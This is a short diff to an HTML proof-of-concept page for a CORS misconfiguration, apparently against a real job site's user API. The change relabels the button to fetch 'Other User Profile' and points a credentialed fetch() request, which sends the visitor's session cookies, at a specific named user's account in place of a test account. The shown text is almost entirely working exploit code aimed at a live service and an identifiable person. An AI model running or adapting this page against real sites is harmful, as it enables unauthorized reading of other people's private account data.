@@ -5,13 +5,13 @@
 </head>
 <body>
   <h2>CORS Misconfiguration PoC</h2>
-  <button id="fetchData">Fetch My Profile</button>
+  <button id="fetchData">Fetch Other User Profile</button>
   <pre id="output"></pre>
 
   <script>
     document.getElementById('fetchData').onclick = async function() {
       try {
-        const response = await fetch('https://jobs.af/api/v2.6/users/test-one', {
+        const response = await fetch('https://jobs.af/api/v2.6/users/hamayoonhamdard77', {
           method: 'GET',
           credentials: 'include',  // sends your cookies/session
           headers: {
